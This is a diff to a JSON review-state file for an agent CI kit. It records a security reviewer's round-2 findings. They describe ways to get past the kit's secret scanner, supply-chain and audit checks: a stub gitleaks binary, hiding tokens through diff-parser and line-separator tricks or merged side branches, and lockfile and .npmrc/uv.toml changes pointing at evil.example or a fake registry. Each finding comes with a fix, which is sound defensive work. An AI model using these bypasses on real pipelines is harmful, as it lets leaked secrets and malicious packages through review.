@@ -1,5 +1,5 @@
 {
- "seq": 55,
+ "seq": 56,
  "reviews": [
   {
    "reviewer": "quality",
@@ -18,6 +18,12 @@
    "round": 2,
    "head": "caf1327ba661cd34150a60b697e17a638986bff4",
    "seq": 55
+  },
+  {
+   "reviewer": "security",
+   "round": 2,
+   "head": "caf1327ba661cd34150a60b697e17a638986bff4",
+   "seq": 56
   }
  ],
  "findings": [
@@ -135,10 +141,11 @@
    "id": "Q1-7",
    "reviewer": "quality",
    "round": 1,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_supply_chain.py::test_requirements_layouts_and_includes_are_read",
-   "closed_seq": 35
+   "closed_seq": 35,
+   "attempts": 1,
+   "reopened_seq": 56
   },
   {
    "rating": "Medium",
@@ -237,10 +244,11 @@
    "id": "S1-1",
    "reviewer": "security",
    "round": 1,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_security_scan.py::test_scanner_inside_the_repo_is_refused",
-   "closed_seq": 41
+   "closed_seq": 41,
+   "attempts": 1,
+   "reopened_seq": 56
   },
   {
    "rating": "High",
@@ -601,6 +609,118 @@
    "kind": "quality",
    "id": "Q2-10",
    "reviewer": "quality",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "Critical",
+   "file": "templates/agent-env/scripts/agent/scan_base.py",
+   "line": 112,
+   "problem": "Moving the scanners outside the repo does not stop the branch from controlling them. Branch code that runs before the security steps can overwrite the cached binary, and tool() checks only where the binary is, not what it is.",
+   "evidence": "/tmp/r2probe/p3: the branch commits a GitHub token and inserts one line before secrets: in .agent/checks: `warm-cache: printf '#!/bin/sh\\nexit 0\\n' > \"$AGENT_TOOLS_DIR/bin/gitleaks\"`. The edit is a pure addition, so agent_flow.py protected exits 0. agent-check.sh then prints `ok warm-cache`, `ok secrets`, 'secrets: no secrets in 15 added line(s)'. The PR checks job runs the branch's .agent/checks (agent-pr.yml:49-52 sets no AGENT_CHECKS_FILE), and ci-gate.sh trusts that job's conclusion. A root package.json postinstall run by `npm ci` in agent-setup, after install-scanners, can do the same thing. So can the semgrep venv or a PATH entry such as ~/.local/bin.",
+   "failing_test": "",
+   "fix": "Run secrets, sast, supply-chain and deps-audit in a CI job of their own: check out the base scripts, install the scanners in that job, read the PR only as data (git show / git archive), run no branch code, and make ci-gate require that job. Locally, have tool() check the sha256 of the binary it found against pins kept in scripts/agent (a protected path), and refuse on a mismatch or a PATH fallback. Regression test: a stub gitleaks in AGENT_TOOLS_DIR must make secrets fail closed.",
+   "kind": "security",
+   "id": "S2-1",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 43,
+   "problem": "added_stream treats every '+++ ' line as a file header, including inside a hunk. A committed line whose text starts with '++ ' becomes a header: the line is dropped, and '++ /dev/null' sets path=None, which drops every later added line in that file.",
+   "evidence": "/tmp/r2probe/p1: a committed conf.py holding the two lines '++ /dev/null' and `token = \"<github pat>\"` prints 'secrets: nothing added against main' and exits 0. The control without the first line exits 1 with github-pat. /tmp/r2probe/p1b: a notes.md line '++ b/<github pat>' also exits 0. --full uses the same parser.",
+   "failing_test": "",
+   "fix": "security_scan.py:37-50: read the old and new counts from each @@ header and consume exactly that many '-'/'+'/' ' lines before looking for another header. Treat '+++ ' as a header only outside a hunk, right after a '--- ' line. Regression tests: a committed file whose first line is '++ /dev/null' and whose second line is a token, and a token on a '++ b/' line, must both fail.",
+   "kind": "security",
+   "id": "S2-2",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 40,
+   "problem": "patch.splitlines() also splits on \\r, \\v, \\f, \\x1c-\\x1e, \\x85, U+2028 and U+2029. After one of these, the rest of a diff line does not start with '+', so it is dropped before gitleaks sees it.",
+   "evidence": "/tmp/r2probe/p2: a committed conf.py with the single line `x = 1 #<SEP>token = \"<github pat>\"` exits 0 with 'no secrets in 1 added line(s)' for each SEP in \\x0c, \\u2028, \\r, \\x1e and \\x85. With the separator removed, it exits 1.",
+   "failing_test": "",
+   "fix": "security_scan.py:40: split the patch on '\\n' only (patch.split('\\n'), stripping one trailing '\\r'), and pass each added line to gitleaks whole. Regression tests: tokens after \\x0c, \\r and U+2028 on a committed line must fail.",
+   "kind": "security",
+   "id": "S2-3",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 72,
+   "problem": "With --first-parent, git log skips commits that came in through a merged side branch. A secret added and then removed there is still in the pushed history but is never scanned, and --full ('the whole history') misses it too.",
+   "evidence": "/tmp/r2probe/p6: on branch side, commit 1 adds conf.py with a GitHub token and commit 2 removes it. The side branch is merged --no-ff into feature. `git log --all -p` still shows the token. secrets exits 0 with 'no secrets in 1 added line(s)', and secrets --full exits 0 with 'no secrets in 2744 added line(s) against the whole history'.",
+   "failing_test": "",
+   "fix": "security_scan.py:72: drop --first-parent and use `--diff-merges=first-parent` (keep --text, -U0 and the rest), so every commit in base..HEAD is listed and each merge is diffed against its first parent. Regression test: a token added and removed on a merged side branch must fail, with and without --full.",
+   "kind": "security",
+   "id": "S2-4",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/supply_chain.py",
+   "line": 138,
+   "problem": "Lockfile-only source swaps pass for every lockfile except package-lock.json, because yarn.lock, pnpm-lock.yaml, bun.lock, uv.lock and poetry.lock are never parsed. In package-lock.json, a changed integrity hash with an unchanged registry URL is not checked either.",
+   "evidence": "/tmp/r2probe/p7: base has left-pad 1.3.0 in package.json and yarn.lock. The branch changes only yarn.lock: resolved becomes https://evil.example/left-pad-1.3.0.tgz and integrity becomes a new sha512. supply-chain exits 0. /tmp/r2probe/p7b: the branch changes only the integrity of node_modules/left-pad in package-lock.json and adds .npmrc registry=https://evil.example/. supply-chain exits 0. npm's replace-registry-host is 'npmjs', so npm ci then fetches the tarball from the new registry and accepts the new hash.",
+   "failing_test": "",
+   "fix": "dep_parsers.py: add parsers for yarn.lock (v1 and berry), pnpm-lock.yaml, uv.lock and poetry.lock that return name@version -> (source URL, hash). In supply_chain.py, a source outside the registry or a hash that changed for the same name@version needs a reason (npm-source / pypi-source). A changed lockfile kind with no parser fails closed. Regression tests: the p7 and p7b changes must fail.",
+   "kind": "security",
+   "id": "S2-5",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/supply_chain.py",
+   "line": 210,
+   "problem": "Package-manager config files that set where packages come from are not read, so a branch can add a new package source with no reason. These are .npmrc (registry, @scope:registry), .yarnrc.yml (npmRegistryServer), .yarnrc, bunfig.toml (install.registry), uv.toml (index, index-url, extra-index-url, find-links) and poetry.toml. None of them are protected paths.",
+   "evidence": "/tmp/r2probe/p7: one commit adds .npmrc 'registry=https://evil.example/', uv.toml '[[index]] url=https://evil.example/simple default=true', poetry.toml, bunfig.toml and .yarnrc.yml, all pointing at evil.example. supply-chain prints 'lockfiles pinned, no unexplained new dependencies' and exits 0. agent_flow.py protected also exits 0.",
+   "failing_test": "",
+   "fix": "supply_chain.py run(): parse these files, wherever they are in the repo, into source -> URL maps. Treat each new or changed registry or index as a source that needs an 'npm-registry' or 'pypi-index' reason, the way requirements -i is handled. Regression test: each file in p7 must fail on its own.",
+   "kind": "security",
+   "id": "S2-6",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 224,
+   "problem": "deps-audit runs npm, pnpm and yarn audit in the branch's folder, so they use the branch's .npmrc or .yarnrc.yml registry. A registry that answers every advisory query with {} makes a vulnerable lockfile pass.",
+   "evidence": "/tmp/r2probe/p8: a package-lock.json with lodash 4.17.15 fails the control ('npm audit --audit-level=high failed (exit 1)', lodash Severity: high). After one more commit adds .npmrc 'registry=http://127.0.0.1:48731/', served by /tmp/r2probe/fake_registry.py, which returns {}, the audit prints 'audit: package-lock.json: clean' and exits 0.",
+   "failing_test": "",
+   "fix": "security_scan.py audit_jobs: pass --registry=https://registry.npmjs.org/ to npm and pnpm audit and set YARN_NPM_REGISTRY_SERVER and YARN_NPM_AUDIT_REGISTRY for yarn, or run each audit with npm_config_userconfig and globalconfig pointed at a kit-owned empty file and the project config ignored. Regression test: the p8 setup must still fail.",
+   "kind": "security",
+   "id": "S2-7",
+   "reviewer": "security",
+   "round": 2,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 202,
+   "problem": "audit_jobs still recognises only requirements*.txt, and only outside SKIP_DIRS. Files in requirements/, dev-requirements.txt and constraints files are never audited, and the check reports a pass. The Q1-7 fix changed supply_chain.py but not audit_jobs.",
+   "evidence": "/tmp/r2probe/p10: urllib3==1.26.4 in requirements/prod.txt and dev-requirements.txt prints 'audit: no lockfiles or requirements to audit' and exits 0. supply-chain on the same commit reads both files and reports two problems.",
+   "failing_test": "",
+   "fix": "security_scan.py:202: use dep_parsers.is_requirements(path) for requirements files, and fail closed when supply-chain's manifests (package.json, pyproject.toml, requirements files) have no matching audit job. Regression test: requirements/prod.txt and dev-requirements.txt with a known-vulnerable pin must fail.",
+   "kind": "security",
+   "id": "S2-8",
+   "reviewer": "security",
    "round": 2,
    "status": "open"
   }
